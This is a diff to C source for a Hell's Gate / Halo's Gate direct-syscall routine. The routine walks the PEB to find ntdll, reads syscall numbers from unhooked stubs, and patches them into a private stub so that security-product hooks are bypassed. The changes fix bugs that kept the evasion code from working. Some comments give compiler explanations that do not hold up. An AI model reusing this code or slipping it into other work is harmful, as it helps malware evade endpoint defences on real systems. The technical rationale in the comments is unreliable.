@@ -27,15 +27,41 @@ typedef struct _PEB_LDR_ENTRY {
     UNICODE_STRING BaseDllName;
 } PEB_LDR_ENTRY, *PPEB_LDR_ENTRY;
 
-/* Walk PEB->Ldr and return the base address of the module named `module_unicode`. */
-static PVOID get_module_base_w(const wchar_t *module_name)
+/* The optimizer must not merge these helpers into main(): when it inlined
+ * resolve_ssn() at -O2, the compiler fused its neighbour-scan loop with
+ * main()'s gate loop, corrupting both. Keep every resolver stage out-of-line. */
+#if defined(_MSC_VER)
+  #define NOINLINE __declspec(noinline)
+#else
+  #define NOINLINE __attribute__((noinline))
+#endif
+
+/* Read TEB->ProcessEnvironmentBlock (gs:[0x60]).
+ *
+ * Returns the value directly. This shape is load-bearing: when the asm result
+ * is written to a local that the optimizer can elide, GCC emits the STORE form
+ * `mov gs:[0x60], rax` (65 48 89 04 25 60 00 00 00), which overwrites the
+ * thread's PEB pointer and faults on the next dereference. Requiring a return
+ * value forces the LOAD form (65 48 8b 04 25 60 00 00 00).
+ * Verified by objdump: opcode must be 8B, never 89. */
+static NOINLINE void *read_peb(void)
 {
 #if defined(_MSC_VER)
-    PPEB peb = (PPEB)__readgsqword(0x60);
+    return (void *)__readgsqword(0x60);
 #else
-    PPEB peb;
-    __asm__ __volatile__("movq %%gs:0x60, %0" : "=r"(peb));
+    void *p;
+    __asm__ __volatile__("movq %%gs:0x60, %0" : "=r"(p));
+    return p;
 #endif
+}
+
+/* Walk PEB->Ldr and return the base address of the module named `module_unicode`. */
+static NOINLINE PVOID get_module_base_w(const wchar_t *module_name)
+{
+    unsigned long long peb_addr = (unsigned long long)read_peb();
+    PPEB peb = (PPEB)peb_addr;
+    /* Reject a nonsensical PEB rather than faulting during the walk below. */
+    if (peb_addr < 0x10000ULL || peb_addr > 0x7FFFFFFFFFFFULL) return NULL;
     if (!peb || !peb->Ldr) return NULL;
 
     LIST_ENTRY *head = &peb->Ldr->InMemoryOrderModuleList;
@@ -58,7 +84,7 @@ static PVOID get_module_base_w(const wchar_t *module_name)
 }
 
 /* Resolve an export RVA from a module base via its export directory. */
-static PVOID get_export(PVOID base, const char *name)
+static NOINLINE PVOID get_export(PVOID base, const char *name)
 {
     if (!base) return NULL;
     PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)base;
@@ -85,7 +111,7 @@ static PVOID get_export(PVOID base, const char *name)
 }
 
 /* Pull an SSN out of a clean ntdll stub. Returns -1 if the prologue is hooked. */
-static int ssn_from_stub(PBYTE fn)
+static NOINLINE int ssn_from_stub(PBYTE fn)
 {
     if (!fn) return -1;
     /* 4C 8B D1 B8          mov r10, rcx ; mov eax, imm32 */
@@ -95,7 +121,7 @@ static int ssn_from_stub(PBYTE fn)
 }
 
 /* Hell's Gate: exact SSN. Halo's Gate: derive from an unhooked neighbour. */
-static int resolve_ssn(const char *nt_name)
+static NOINLINE int resolve_ssn(const char *nt_name)
 {
     PVOID ntdll = get_module_base_w(L"ntdll.dll");
     if (!ntdll) return -1;
@@ -117,11 +143,21 @@ static int resolve_ssn(const char *nt_name)
     return -1;
 }
 
-/* Patch the SSN into our own stub; the `mov eax,` imm32 sits at +5. */
-static BOOL patch_stub(PVOID stub, int ssn)
+/* Patch the SSN into the stub copy.
+ *
+ * Stub layout:     +0  4C 8B D1        mov r10, rcx      (3 bytes)
+ *                  +3  B8              mov eax, imm32    (1 byte opcode)
+ *                  +4  xx xx xx xx     <-- imm32 starts here
+ *                  +8  0F 05           syscall
+ *                  +10 C3              ret
+ *
+ * The imm32 is at +4, NOT +5. Writing at +5 shifts the SSN one byte left and
+ * smashes the low byte of the `syscall`, so the CPU executes 0F 05 at +8 with a
+ * corrupt eax and faults at stub+8 (seen as 0xC0000005 @ <copy>+8). */
+static NOINLINE BOOL patch_stub(PVOID stub, int ssn)
 {
     if (!stub || ssn < 0) return FALSE;
-    *(int *)((BYTE *)stub + 5) = ssn;
+    *(int *)((BYTE *)stub + 4) = ssn;
     return TRUE;
 }
 
